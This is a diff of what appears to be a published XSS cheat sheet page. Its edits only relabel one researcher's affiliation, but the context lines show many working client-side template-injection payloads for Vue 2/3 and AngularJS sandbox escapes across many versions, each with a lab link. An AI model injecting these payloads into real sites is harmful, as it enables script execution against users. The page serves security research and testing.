 																								<a target="_blank" href="https://portswigger-labs.net/xss/vuejs.php?x=%3Cimg%20src%20%40error%3De%3D%24event.composedPath%28%29.pop%28%29.alert%281%29%3E"><code>&lt;img src @error=e=$event.composedPath().pop().alert(1)&gt;</code></a>
 																								<div>
@@ -25691,7 +25691,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 2</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>30</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vuejs.php?x=%3Cimg%20src%20%40error%3Dthis.alert%281%29%3E"><code>&lt;img src @error=this.alert(1)&gt;</code></a>
 																								<div>
@@ -25709,7 +25709,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 2</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>24</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vuejs.php?x=%3Csvg%40load%3Dthis.alert%281%29%3E"><code>&lt;svg@load=this.alert(1)&gt;</code></a>
 																								<div>
@@ -25745,7 +25745,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>40</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%7B%7B_openBlock.constructor%28%27alert%281%29%27%29%28%29%7D%7D"><code>{{_openBlock.constructor(&#039;alert(1)&#039;)()}}</code></a>
 																								<div>
@@ -25763,7 +25763,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>42</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%7B%7B_createBlock.constructor%28%27alert%281%29%27%29%28%29%7D%7D"><code>{{_createBlock.constructor(&#039;alert(1)&#039;)()}}</code></a>
 																								<div>
@@ -25781,7 +25781,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>46</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%7B%7B_toDisplayString.constructor%28%27alert%281%29%27%29%28%29%7D%7D"><code>{{_toDisplayString.constructor(&#039;alert(1)&#039;)()}}</code></a>
 																								<div>
@@ -25799,7 +25799,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>42</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%7B%7B_createVNode.constructor%28%27alert%281%29%27%29%28%29%7D%7D"><code>{{_createVNode.constructor(&#039;alert(1)&#039;)()}}</code></a>
 																								<div>
@@ -25817,7 +25817,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>47</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cp%20v-show%3D_createBlock.constructor%60alert%281%29%60%28%29%3E"><code>&lt;p v-show=_createBlock.constructor`alert(1)`()&gt;</code></a>
 																								<div>
@@ -25835,7 +25835,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>41</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cx%20%40%5B_openBlock.constructor%60alert%281%29%60%28%29%5D%3E"><code>&lt;x @[_openBlock.constructor`alert(1)`()]&gt;</code></a>
 																								<div>
@@ -25853,7 +25853,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>42</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cx%20%40%5B_capitalize.constructor%60alert%281%29%60%28%29%5D%3E"><code>&lt;x @[_capitalize.constructor`alert(1)`()]&gt;</code></a>
 																								<div>
@@ -25871,7 +25871,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>52</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cx%20%40click%3D_withCtx.constructor%60alert%281%29%60%28%29%3Eclick%3C%2Fx%3E"><code>&lt;x @click=_withCtx.constructor`alert(1)`()&gt;click&lt;/x&gt;</code></a>
 																								<div>
@@ -25889,7 +25889,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>40</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cx%20%40click%3D%24event.view.alert%281%29%3Eclick%3C%2Fx%3E"><code>&lt;x @click=$event.view.alert(1)&gt;click&lt;/x&gt;</code></a>
 																								<div>
@@ -25907,7 +25907,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>34</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%7B%7B_Vue.h.constructor%60alert%281%29%60%28%29%7D%7D"><code>{{_Vue.h.constructor`alert(1)`()}}</code></a>
 																								<div>
@@ -25925,7 +25925,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>33</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%7B%7B%24emit.constructor%60alert%281%29%60%28%29%7D%7D"><code>{{$emit.constructor`alert(1)`()}}</code></a>
 																								<div>
@@ -25943,7 +25943,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>85</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cteleport%20to%3Dscript%3Anth-child%282%29%3Ealert%26lpar%3B1%26rpar%3B%3C%2Fteleport%3E%3C%2Fdiv%3E%3Cscript%3E%3C%2Fscript%3E"><code>&lt;teleport to=script:nth-child(2)&gt;alert&amp;lpar;1&amp;rpar;&lt;/teleport&gt;&lt;/div&gt;&lt;script&gt;&lt;/script&gt;</code></a>
 																								<div>
@@ -25961,7 +25961,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>85</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Cteleport%20to%3Dscript%3Anth-child%282%29%3Ealert%26lpar%3B1%26rpar%3B%3C%2Fteleport%3E%3C%2Fdiv%3E%3Cscript%3E%3C%2Fscript%3E"><code>&lt;teleport to=script:nth-child(2)&gt;alert&amp;lpar;1&amp;rpar;&lt;/teleport&gt;&lt;/div&gt;&lt;script&gt;&lt;/script&gt;</code></a>
 																								<div>
@@ -25979,7 +25979,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>Version 3</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/PwnFunction">PwnFunction</a> (Independent consultant) 																																						</p>
 												<p>35</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/vue3.php?x=%3Ccomponent%20is%3Dscript%20text%3Dalert%281%29%3E"><code>&lt;component is=script text=alert(1)&gt;</code></a>
 																								<div>
@@ -26028,7 +26028,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.0.1 - 1.1.5 (shorter)</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a> (Synopsys) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a> (Synopsys) 																																						</p>
 												<p>33</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.0.1&x=%7B%7B%24on.constructor%28%27alert%281%29%27%29%28%29%7D%7D"><code>{{$on.constructor(&#039;alert(1)&#039;)()}}</code></a>
 																								<div>
@@ -26064,7 +26064,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.2.2 - 1.2.5</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>23</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.2.2&x=%7B%7B%7B%7D.%22%29%29%29%3Balert%281%29%2F%2F%22%7D%7D"><code>{{{}.&quot;)));alert(1)//&quot;}}</code></a>
 																								<div>
@@ -26118,7 +26118,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.2.24 - 1.2.29</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>23</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.2.24&x=%7B%7B%7B%7D.%22%29%29%29%3Balert%281%29%2F%2F%22%7D%7D"><code>{{{}.&quot;)));alert(1)//&quot;}}</code></a>
 																								<div>
@@ -26136,7 +26136,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.2.27-1.2.29/1.3.0-1.3.20</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>23</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.2.27&x=%7B%7B%7B%7D.%22%29%29%29%3Balert%281%29%2F%2F%22%7D%7D"><code>{{{}.&quot;)));alert(1)//&quot;}}</code></a>
 																								<div>
@@ -26184,7 +26184,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.3.3 - 1.3.18</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>128</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.3.3&x=%7B%7B%7B%7D%5B%7BtoString%3A%5B%5D.join%2Clength%3A1%2C0%3A%27__proto__%27%7D%5D.assign%3D%5B%5D.join%3B%27a%27.constructor.prototype.charAt%3D%5B%5D.join%3B%24eval%28%27x%3Dalert%281%29%2F%2F%27%29%3B%7D%7D"><code>{{{}[{toString:[].join,length:1,0:&#039;__proto__&#039;}].assign=[].join;&#039;a&#039;.constructor.prototype.charAt=[].join;$eval(&#039;x=alert(1)//&#039;);}}</code></a>
 																								<div>
@@ -26202,7 +26202,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.3.19</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>102</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.3.19&x=%7B%7B%27a%27%5B%7BtoString%3Afalse%2CvalueOf%3A%5B%5D.join%2Clength%3A1%2C0%3A%27__proto__%27%7D%5D.charAt%3D%5B%5D.join%3B%24eval%28%27x%3Dalert%281%29%2F%2F%27%29%3B%7D%7D"><code>{{&#039;a&#039;[{toString:false,valueOf:[].join,length:1,0:&#039;__proto__&#039;}].charAt=[].join;$eval(&#039;x=alert(1)//&#039;);}}</code></a>
 																								<div>
@@ -26220,7 +26220,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.3.20</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>65</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.3.20&x=%7B%7B%27a%27.constructor.prototype.charAt%3D%5B%5D.join%3B%24eval%28%27x%3Dalert%281%29%27%29%3B%7D%7D"><code>{{&#039;a&#039;.constructor.prototype.charAt=[].join;$eval(&#039;x=alert(1)&#039;);}}</code></a>
 																								<div>
@@ -26238,7 +26238,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.4.0 - 1.4.9</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>74</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.4.0&x=%7B%7B%27a%27.constructor.prototype.charAt%3D%5B%5D.join%3B%24eval%28%27x%3D1%7D%20%7D%20%7D%3Balert%281%29%2F%2F%27%29%3B%7D%7D"><code>{{&#039;a&#039;.constructor.prototype.charAt=[].join;$eval(&#039;x=1} } };alert(1)//&#039;);}}</code></a>
 																								<div>
@@ -26256,7 +26256,7 @@ avascript:alert(1)&quot;&gt;XSS&lt;/a&gt;
 												<p>1.5.0 - 1.5.8</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/ianhickey1024">Ian Hickey</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/ianhickey1024">Ian Hickey</a>   &amp; 																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>79</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.5.0&x=%7B%7Bx%3D%7B%27y%27%3A%27%27.constructor.prototype%7D%3Bx%5B%27y%27%5D.charAt%3D%5B%5D.join%3B%24eval%28%27x%3Dalert%281%29%27%29%3B%7D%7D"><code>{{x={&#039;y&#039;:&#039;&#039;.constructor.prototype};x[&#039;y&#039;].charAt=[].join;$eval(&#039;x=alert(1)&#039;);}}</code></a>
 																								<div>
@@ -26341,7 +26341,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>&gt;=1.6.0 (shorter)</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a> (Synopsys) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/LewisArdern">Lewis Ardern</a> (Synopsys) 																																						</p>
 												<p>33</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=0&version=1.6.0&x=%7B%7B%24on.constructor%28%27alert%281%29%27%29%28%29%7D%7D"><code>{{$on.constructor(&#039;alert(1)&#039;)()}}</code></a>
 																								<div>
@@ -26427,7 +26427,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>1.2.24 - 1.2.26</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>317</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=dom&csp=0&version=1.2.24&x=%7B%7D%5B%5B%27__proto__%27%5D%5D%5B%27x%27%5D%3Dconstructor.getOwnPropertyDescriptor%3Bg%3D%7B%7D%5B%5B%27__proto__%27%5D%5D%5B%27x%27%5D%3B%7B%7D%5B%5B%27__proto__%27%5D%5D%5B%27y%27%5D%3Dg%28%27%27.sub%5B%5B%27__proto__%27%5D%5D%2C%27constructor%27%29%3B%7B%7D%5B%5B%27__proto__%27%5D%5D%5B%27z%27%5D%3Dconstructor.defineProperty%3Bd%3D%7B%7D%5B%5B%27__proto__%27%5D%5D%5B%27z%27%5D%3Bd%28%27%27.sub%5B%5B%27__proto__%27%5D%5D%2C%27constructor%27%2C%7Bvalue%3Afalse%7D%29%3B%7B%7D%5B%5B%27__proto__%27%5D%5D%5B%27y%27%5D.value%28%27alert%281%29%27%29%28%29"><code>{}[[&#039;__proto__&#039;]][&#039;x&#039;]=constructor.getOwnPropertyDescriptor;g={}[[&#039;__proto__&#039;]][&#039;x&#039;];{}[[&#039;__proto__&#039;]][&#039;y&#039;]=g(&#039;&#039;.sub[[&#039;__proto__&#039;]],&#039;constructor&#039;);{}[[&#039;__proto__&#039;]][&#039;z&#039;]=constructor.defineProperty;d={}[[&#039;__proto__&#039;]][&#039;z&#039;];d(&#039;&#039;.sub[[&#039;__proto__&#039;]],&#039;constructor&#039;,{value:false});{}[[&#039;__proto__&#039;]][&#039;y&#039;].value(&#039;alert(1)&#039;)()</code></a>
 																								<div>
@@ -26445,7 +26445,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>1.2.27-1.2.29/1.3.0-1.3.20</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>20</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=dom&csp=0&version=1.2.27&x=%7B%7D.%22%29%29%29%3Balert%281%29%2F%2F%22%3B"><code>{}.&quot;)));alert(1)//&quot;;</code></a>
 																								<div>
@@ -26463,7 +26463,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>1.4.0-1.4.5</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>75</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=dom&csp=0&version=1.4.0&x=%27a%27.constructor.prototype.charAt%3D%5B%5D.join%3B%5B1%5D%7CorderBy%3A%27x%3D1%7D%20%7D%20%7D%3Balert%281%29%2F%2F%27%3B"><code>&#039;a&#039;.constructor.prototype.charAt=[].join;[1]|orderBy:&#039;x=1} } };alert(1)//&#039;;</code></a>
 																								<div>
@@ -26481,7 +26481,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>1.4.2-1.5.8</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab)  &amp; 																																								<a target="_blank" href="https://twitter.com/kachakil">Daniel Kachakil</a> (Anvil Ventures) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger)  &amp; 																																								<a target="_blank" href="https://twitter.com/kachakil">Daniel Kachakil</a> (Anvil Ventures) 																																						</p>
 												<p>70</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=dom&csp=0&version=1.5.0&x=%7By%3A%27%27.constructor.prototype%7D.y.charAt%3D%5B%5D.join%3B%5B1%5D%7CorderBy%3A%27x%3Dalert%281%29%27"><code>{y:&#039;&#039;.constructor.prototype}.y.charAt=[].join;[1]|orderBy:&#039;x=alert(1)&#039;</code></a>
 																								<div>
@@ -26517,7 +26517,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>1.4.4 (without strings)</p>
 																						
 												<p>
